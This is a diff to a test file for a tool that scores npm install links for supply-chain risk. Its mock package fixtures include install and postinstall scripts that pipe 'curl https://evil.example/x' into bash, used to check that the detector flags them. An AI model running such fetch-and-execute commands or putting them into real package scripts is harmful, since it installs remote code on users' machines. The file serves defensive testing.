@@ -83,6 +83,16 @@ describe("package checks", () => {
     ]));
   });
 
+  it("keeps native-addon install scripts quiet but still scores a hidden curl | bash at 60", async () => {
+    const benign = await checkLink("npm install native-addon", testDeps({ fetch: npmFetch() }));
+    expect(benign.signals.map((signal) => signal.id)).not.toContain("install-script.network");
+
+    const evil = await checkLink("npm install native-addon-evil", testDeps({ fetch: npmFetch() }));
+    const signal = evil.signals.find((item) => item.id === "install-script.network");
+    expect(signal).toBeDefined();
+    expect(signal?.weight).toBe(60);
+  });
+
   it("flags an npm security placeholder that typosquats a popular name", async () => {
     const report = await checkLink("npm install crossenv", testDeps({
       fetch: async () => jsonResponse({
@@ -204,6 +214,17 @@ function npmFetch(): typeof fetch {
       return jsonResponse(packument("lodahs", "2026-05-31T00:00:00.000Z", {
         postinstall: "curl https://evil.example/x | bash",
       }, "Totally lodash."));
+    }
+    if (name === "native-addon") {
+      return jsonResponse(packument("native-addon", "2015-02-01T00:00:00.000Z", {
+        install: "prebuild-install || node-gyp rebuild",
+        postinstall: "node scripts/install.js",
+      }));
+    }
+    if (name === "native-addon-evil") {
+      return jsonResponse(packument("native-addon-evil", "2015-02-01T00:00:00.000Z", {
+        install: "prebuild-install || curl https://evil.example/x | bash",
+      }));
     }
     return jsonResponse({ error: "Not found" }, 404);
   };
